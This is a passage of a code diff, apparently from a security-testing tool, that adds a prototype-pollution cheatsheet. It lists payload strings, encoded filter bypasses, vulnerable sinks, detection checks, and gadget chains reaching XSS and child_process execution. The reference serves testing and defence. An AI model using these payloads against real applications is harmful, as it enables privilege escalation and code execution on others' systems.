+                        `__proto__=x`,
+                        `__proto__[toString]=x`,
+                        `?__proto__.isAdmin=true`,
+                    ],
+                },
+                bypass: {
+                    title: 'Filter Bypass',
+                    items: [
+                        `__pro__proto__to__`,
+                        `constructor[prototype]`,
+                        `constructor.prototype`,
+                        `prototype`,
+                        `%5f%5fproto%5f%5f`,
+                        `\\u005f\\u005fproto\\u005f\\u005f`,
+                        `__proto__:\\n  isAdmin: true`,
+                        `__proto__ in multipart form`,
+                        `__proto__[]=x`,
+                        `constructor[prototype][polluted]=yes`,
+                        `Object.prototype.polluted=yes`,
+                        `{"constructor":{"prototype":{"polluted":true}}}`,
+                        `{"__proto__":{"__proto__":{"polluted":true}}}`,
+                        `{"__proto__":null}`,
+                        `{"__proto__":[]}`,
+                    ],
+                },
+                sinks: {
+                    title: 'Sinks',
+                    items: [
+                        `Object.assign({}, JSON.parse(input))`,
+                        `_.merge({}, input) / _.defaultsDeep({}, input)`,
+                        `$.extend(true, {}, input)`,
+                        `Object.create(input)`,
+                        `for (const k in input) target[k] = input[k]`,
+                        `JSON.parse(input, reviver)`,
+                        `yargs / minimist / qs / lodash.merge / merge-deep`,
+                        `document.location / window.name / postMessage`,
+                        `query-string parse`,
+                        `deephas / set-value / assign-deep`,
+                    ],
+                },
+                detection: {
+                    title: 'Detection',
+                    items: [
+                        `({}).polluted === true`,
+                        `Object.prototype.polluted`,
+                        `({}).toString tampered`,
+                        `JSON.stringify(Object.prototype)`,
+                        `constructor.prototype`,
+                        `Object.getPrototypeOf({})`,
+                        `({}).__proto__.polluted`,
+                        `console.log(({}).polluted) after each input`,
+                        `Server: process.env / child_process gadget`,
+                        `Client: document.cookie / fetch interception`,
+                    ],
+                },
+                gadgets: {
+                    title: 'Gadget Chains',
+                    items: [
+                        `Client: innerHTML XSS via a polluted property`,
+                        `Client: document.cookie / localStorage`,
+                        `Client: fetch / XMLHttpRequest header injection`,
+                        `Server: child_process.exec via polluted shell or env`,
+                        `Server: process.env.NODE_OPTIONS`,
+                        `Server: require('child_process').fork options`,
+                        `EJS / Pug / Handlebars template options pollution`,
+                        `Express res.render options`,
+                        `MongoDB query selector pollution`,
+                        `DOMPurify config pollution`,
+                        `sanitize-html options`,
+                        `axios config pollution`,
+                        `lodash.template settings`,
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                payloads: 'Payloads',
+                bypass: 'Filter Bypass',
+                sinks: 'Sinks',
+                detection: 'Detection',
+                gadgets: 'Gadget Chains',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('Prototype Pollution Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'Prototype Pollution' }),
+    },
 ];
